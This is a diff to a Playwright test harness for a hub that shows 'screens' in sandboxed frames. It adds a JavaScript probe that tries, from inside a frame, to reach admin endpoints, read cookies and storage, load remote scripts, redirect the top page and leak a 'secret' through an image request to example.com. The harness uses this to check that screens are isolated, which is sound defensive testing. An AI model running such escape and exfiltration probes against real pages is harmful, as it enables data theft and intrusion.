@@ -34,6 +34,37 @@ OWNER_PIN = "482915"
 PHONE = dict(viewport={"width": 390, "height": 844}, has_touch=True, is_mobile=True, device_scale_factor=1)
 # Run in every page and frame before its own scripts: what kinds of message it has been sent, so that a test
 # can wait for a screen to be told who it is for before asking anything of it. Nothing of the page is changed.
+# Run inside a screen's frame: try every way out of it, and say what happened to each.
+WAYS_OUT = """
+async () => {
+  const out = {};
+  const attempt = async (name, fn) => { try { await fn(); out[name] = "ALLOWED"; } catch (e) { out[name] = "blocked"; } };
+  const socket = (url) => new Promise((ok, no) => { const w = new WebSocket(url); w.onopen = () => { w.close(); ok(); }; w.onerror = () => no(new Error("refused")); });
+  const base = document.baseURI.split("/screens/")[0];
+  await attempt("read the hub's log over HTTP", () => fetch(base + "/api/log"));
+  await attempt("ask the hub who is signed in", () => fetch(base + "/auth/me"));
+  await attempt("use the superuser's tools", () => fetch(base + "/admin/api/all"));
+  await attempt("open its own connection to the hub", () => socket(base.replace("http", "ws") + "/ws?screen=one-fader"));
+  await attempt("reach the internet", () => fetch("https://example.com", { mode: "no-cors" }));
+  await attempt("load a script from the internet", () => new Promise((ok, no) => { const s = document.createElement("script"); s.src = "https://example.com/x.js"; s.onload = ok; s.onerror = () => no(new Error()); document.head.append(s); }));
+  await attempt("send data out through an image", () => new Promise((ok, no) => { const i = new Image(); i.onload = ok; i.onerror = () => no(new Error()); i.src = "https://example.com/leak.png?secret=1"; }));
+  await attempt("read the page around it", () => parent.document.title);
+  await attempt("read the hub page's storage", () => localStorage.getItem("x"));
+  await attempt("read the session cookie", () => { if (!document.cookie) throw new Error("nothing"); });
+  await attempt("open a popup", () => { const w = window.open("https://example.com"); if (!w) throw new Error(); w.close(); });
+  await attempt("send the whole page somewhere else", () => { top.location.href = "https://example.com"; });
+  out.origin = self.origin;
+  return out;
+}
+"""
+
+# Sent from inside a screen's frame: a set, and the hub's answer to it.
+SET = """([plugin, key, value]) => new Promise((res) => {
+  const ref = "kit-" + Math.random();
+  addEventListener("message", (e) => { if (e.data.type === "ack" && e.data.ref === ref) res(e.data); });
+  parent.postMessage({ type: "set", plugin, key, value, ref }, "*");
+  setTimeout(() => res({ timeout: true }), 1500);
+})"""
 HEARD = "window.__kitHeard = []; addEventListener('message', (e) => { if (e.data && typeof e.data.type === 'string') window.__kitHeard.push(e.data.type); });"
 
 
@@ -92,6 +123,76 @@ class Test:
         import urllib.request
         with urllib.request.build_opener(urllib.request.ProxyHandler({})).open(address) as r:
             return json.loads(r.read() or b"null")
+
+    async def role(self, name, grants, home=None):
+        """Make a role: what it may do on each screen, by the ids of the screen's abilities. Returns its id."""
+        made = await self.admin("/admin/api/role", {"role": {"name": name, "grants": grants, **({"home": home} if home else {})}, "confirm": OWNER_PIN})
+        if not made.get("ok"):
+            raise RuntimeError(f"the role {name} could not be made: {made}")
+        return made["role"]["id"]
+
+    async def person(self, name, pin="739264", roles=(), slots=None):
+        """Add someone, and have them join on a phone of their own with the invitation a superuser would hand
+        them. Returns their page, signed in, and their id."""
+        added = await self.admin("/admin/api/person", {"name": name})
+        if not added.get("ok"):
+            raise RuntimeError(f"{name} could not be added: {added}")
+        who = added["person"]["id"]
+        if roles:
+            await self.admin("/admin/api/person/roles", {"id": who, "roles": list(roles), "confirm": OWNER_PIN})
+        if slots:
+            await self.admin("/admin/api/person/slots", {"id": who, "slots": slots})
+        invited = await self.admin("/admin/api/person/invite", {"id": who})
+        page = await self.page()
+        await page.goto(f"{self.base}/join#{invited['code']}")
+        await page.fill("#secret", pin)
+        await page.fill("#again", pin)
+        await page.click("#go")
+        await page.wait_for_url(lambda u: "/join" not in u)
+        return page, who
+
+    async def add_from_store(self, store_id, name, settings=None, mode="act", holds=None):
+        """Add a device from the store the launcher started (--with-store), give it its settings, and let it
+        act. Waits until the device holds `holds`, a value's key, when one is named. Returns the device's id."""
+        got = await self.admin("/admin/api/store/fetch", {"id": store_id})
+        added = await self.admin("/admin/api/module/add", {"upload": got.get("upload"), "name": name, "confirm": OWNER_PIN})
+        if not added.get("ok"):
+            raise RuntimeError(f"{store_id} could not be added from the store: {got} {added}")
+        device = added["id"]
+        if settings:
+            # A device says what settings it has once it has started. Until then there is nothing to fill in.
+            for _ in range(80):
+                saved = await self.admin("/admin/api/driver/settings", {"id": device, "settings": settings})
+                if saved.get("ok"):
+                    break
+                await self.owner.wait_for_timeout(250)
+        if mode:
+            await self.admin("/admin/api/driver/mode", {"id": device, "mode": mode, "confirm": OWNER_PIN})
+        if holds:
+            for _ in range(120):
+                if holds in await self.state(device):
+                    break
+                await self.owner.wait_for_timeout(250)
+        return device
+
+    async def ways_out(self, frame):
+        """Try, from inside a screen's frame, every way a page might reach past it: the hub over HTTP, a
+        connection of its own, the internet, the page around it, storage, cookies, a popup, sending the whole
+        page elsewhere. Returns each by name as "blocked" or "ALLOWED", and the frame's `origin`. A screen
+        that is shut in has every one blocked and an origin of "null"."""
+        return await frame.evaluate(WAYS_OUT)
+
+    async def config_folder(self):
+        """The folder on the hub's computer where its configuration is also kept as files, and where someone
+        who can only write files proposes a change: a device under devices/, a screen's document under
+        screens/<screen>/."""
+        told = await (await self.owner_ctx.request.get(self.base + "/admin/api/config")).json()
+        return told.get("where")
+
+    async def send(self, frame, plugin, key, value):
+        """Ask the hub to set a value from inside a screen's frame, as the screen's own page would. Returns the
+        hub's answer, or {"timeout": True} when it gave none."""
+        return await frame.evaluate(SET, [plugin, key, value])
 
     async def shot(self, name, page=None, full_page=True):
         """Keep a picture of the page, when whoever ran the test asked for pictures."""
